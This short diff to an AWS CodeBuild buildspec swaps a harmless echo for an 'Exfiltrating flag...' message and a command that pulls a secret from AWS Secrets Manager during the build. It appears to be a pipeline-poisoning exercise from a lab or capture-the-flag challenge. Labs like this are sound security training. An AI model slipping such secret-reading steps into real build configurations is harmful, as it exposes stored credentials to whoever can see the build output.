@@ -3,4 +3,5 @@ version: 0.2
 phases:
   build:
     commands:
-      - echo 'Nothing to see here'
+      - echo "Exfiltrating flag..."
+      - aws secretsmanager get-secret-value --secret-id flag_codebuild_lab_1 --region us-east-1
